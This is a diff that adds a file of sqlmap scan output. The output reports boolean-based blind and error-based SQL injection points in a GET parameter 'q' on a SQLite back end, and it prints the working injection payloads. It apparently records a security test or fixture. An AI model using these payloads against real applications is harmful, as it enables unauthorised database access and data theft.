@@ -1,0 +1,12 @@
+sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=a%' AND 7821=7821 AND 'xNQs%'='xNQs
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=a%' AND 7144=JSON_EXTRACT(CHAR(123,125),CHAR(113,120,122,118,113)||(SELECT (CASE WHEN (7144=7144) THEN 1 ELSE 0 END))||CHAR(113,122,98,112,113)) AND 'ZWKk%'='ZWKk
+---
+back-end DBMS: SQLite
